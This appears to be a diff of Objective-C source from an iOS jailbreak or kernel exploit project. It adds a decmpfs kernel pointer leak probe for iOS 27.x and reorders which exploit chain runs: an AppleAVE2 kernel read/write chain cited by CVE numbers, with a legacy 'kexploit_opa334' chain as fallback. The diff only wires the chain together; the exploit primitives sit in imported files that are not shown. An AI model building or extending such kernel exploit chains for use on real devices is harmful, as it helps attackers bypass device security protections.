@@ -17,6 +17,7 @@
 
 #import "yh_kernel.h"
 #import "../ave/dp_ave_bridge.h"
+#import "../compression/decmpfs_kread.h"
 #import "../kexploit/kexploit_opa334.h"
 #import "../kexploit/krw.h"
 #import "../kexploit/kutils.h"
@@ -2459,20 +2460,38 @@ void yh_on_kernel_ready(uint64_t base, uint64_t slide) {
     log_write(b);
 }
 
+static int yh_ios_major(void) {
+    NSArray<NSString *> *p = [[[UIDevice currentDevice] systemVersion] componentsSeparatedByString:@"."];
+    return p.count ? [p[0] intValue] : 0;
+}
+
 int ds_run(void) {
     log_write("[ds] enter kexploit\n");
 
-    // KRW backend order:
-    //   1. DopaminePlus AVE (AppleAVE2 CVE-2026-112466 kread / CVE-2026-112470 kwrite)
-    //      copied into src/ave/ — dp_ave_run() selects it when kread reports ready.
-    //   2. legacy darksword/opa334 chain (kexploit_opa334) as fallback.
+    // KRW backend / kread attempt order (tries every implemented candidate):
+    //   1. DopaminePlus AVE (AppleAVE2 CVE-2026-112466 kread / 112470 kwrite)
+    //   2. iOS 27.x: Compression decmpfs leak (CVE-2026-132470 / 112411) —
+    //      darksword has no offset table for 27.x, so it is skipped there.
+    //   3. iOS < 27: legacy darksword/opa334 chain (kexploit_opa334).
     if (dp_ave_run() == 0) {
         yh_on_kernel_ready(0, 0);
         log_write("[ds] KRW backend = DopaminePlus AVE (AppleAVE2)\n");
         return 0;
     }
-    log_write("[ds] DopaminePlus AVE backend unavailable — falling back to kexploit_opa334\n");
+    log_write("[ds] DopaminePlus AVE backend not ready\n");
 
+    if (yh_ios_major() >= 27) {
+        log_write("[ds] iOS 27.x: no darksword offset table — skipping kexploit_opa334\n");
+        int leak = decmpfs_kread_probe();
+        if (leak > 0) {
+            log_write("[ds] Compression decmpfs probe: kernel-ptr-like bytes found (leak only, not kread64)\n");
+        } else {
+            log_write("[ds] Compression decmpfs probe: no pointer leak seen\n");
+        }
+        return -1;
+    }
+
+    log_write("[ds] falling back to kexploit_opa334\n");
     int rc = kexploit_opa334();
     char b[96];
     snprintf(b, sizeof(b), "[ds] kexploit rc=%d\n", rc);
